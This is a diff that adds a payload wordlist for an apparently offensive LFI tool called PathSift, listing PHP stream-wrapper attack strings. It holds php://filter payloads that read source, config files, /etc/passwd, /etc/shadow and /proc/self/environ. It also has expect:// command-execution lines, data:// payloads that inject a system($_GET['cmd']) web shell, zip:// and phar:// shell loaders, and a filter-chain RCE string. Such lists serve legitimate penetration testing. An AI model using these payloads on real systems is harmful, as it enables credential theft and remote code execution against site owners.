@@ -1,0 +1,96 @@
+# PathSift – PHP Wrapper & Stream Payload Library
+# PHP-specific LFI techniques using stream wrappers.
+# These require the target to be PHP-based.
+
+# ── php://filter – Base64 encode (reveals PHP source) ────────────────────────
+php://filter/convert.base64-encode/resource=index.php
+php://filter/read=convert.base64-encode/resource=index.php
+php://filter/convert.base64-encode/resource=../index.php
+php://filter/convert.base64-encode/resource=../../index.php
+php://filter/convert.base64-encode/resource=../../../index.php
+php://filter/convert.base64-encode/resource=config.php
+php://filter/convert.base64-encode/resource=../config.php
+php://filter/convert.base64-encode/resource=../../config.php
+php://filter/convert.base64-encode/resource=../includes/config.php
+php://filter/convert.base64-encode/resource=includes/config.php
+php://filter/convert.base64-encode/resource=settings.php
+php://filter/convert.base64-encode/resource=../settings.php
+php://filter/convert.base64-encode/resource=database.php
+php://filter/convert.base64-encode/resource=db.php
+php://filter/convert.base64-encode/resource=connect.php
+php://filter/convert.base64-encode/resource=functions.php
+php://filter/convert.base64-encode/resource=admin/config.php
+php://filter/convert.base64-encode/resource=../admin/config.php
+
+# ── php://filter – Read arbitrary system files ───────────────────────────────
+php://filter/convert.base64-encode/resource=/etc/passwd
+php://filter/convert.base64-encode/resource=/etc/shadow
+php://filter/convert.base64-encode/resource=/etc/hosts
+php://filter/convert.base64-encode/resource=/proc/self/environ
+php://filter/read=convert.base64-encode/resource=/etc/passwd
+php://filter/read=convert.base64-encode/resource=/proc/self/environ
+
+# ── php://filter – Rot13 (another encoding option) ───────────────────────────
+php://filter/read=string.rot13/resource=index.php
+php://filter/string.rot13/resource=index.php
+php://filter/string.rot13/resource=config.php
+php://filter/read=string.rot13/resource=/etc/passwd
+
+# ── php://filter – Zlib (compressed encoding) ────────────────────────────────
+php://filter/zlib.deflate/convert.base64-encode/resource=index.php
+php://filter/convert.zlib.deflate|convert.base64-encode/resource=index.php
+php://filter/zlib.inflate/resource=index.php
+
+# ── php://filter – Chained filters ───────────────────────────────────────────
+php://filter/convert.base64-encode|convert.base64-encode/resource=index.php
+php://filter/read=convert.base64-encode/convert.base64-encode/resource=index.php
+
+# ── php://filter – iconv (character set conversion) ──────────────────────────
+php://filter/convert.iconv.utf-8.utf-16/resource=index.php
+php://filter/convert.iconv.utf-8.utf-16le/resource=/etc/passwd
+
+# ── php://input (execute POST body as PHP) ────────────────────────────────────
+php://input
+
+# ── php://stdin / stdout ─────────────────────────────────────────────────────
+php://stdin
+php://stdout
+php://stderr
+php://memory
+php://temp
+
+# ── expect:// (remote code execution if enabled) ─────────────────────────────
+expect://id
+expect://whoami
+expect://ls
+expect://uname+-a
+
+# ── file:// (explicit local file protocol) ───────────────────────────────────
+file:///etc/passwd
+file:///etc/shadow
+file:///proc/self/environ
+file:///etc/hosts
+file://localhost/etc/passwd
+file://localhost/etc/shadow
+
+# ── data:// (inline data wrapper) ────────────────────────────────────────────
+data://text/plain,<?php echo "pwned"; ?>
+data://text/plain;base64,PD9waHAgZWNobyAncHduZWQnOyA/Pg==
+data:text/plain,<?php system($_GET['cmd']); ?>
+
+# ── zip:// (archive traversal) ───────────────────────────────────────────────
+zip://shell.jpg%23shell.php
+zip://../uploads/shell.zip%23shell.php
+
+# ── phar:// (phar archive wrapper) ───────────────────────────────────────────
+phar://shell.phar/shell.php
+phar://../uploads/shell.phar/shell.php
+
+# ── glob:// (directory listing) ──────────────────────────────────────────────
+glob:///*
+glob:///etc/*
+glob://php-*
+
+# ── PHP filter chain (advanced – generates arbitrary content) ─────────────────
+# These trigger PHP filter chain RCE (PHP 7.x/8.x without require)
+php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.UTF8.UTF16|convert.iconv.UCS-2.UTF8|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.iconv.8859_3.UTF16|convert.iconv.863.SHIFT_JISX0213/resource=index.php
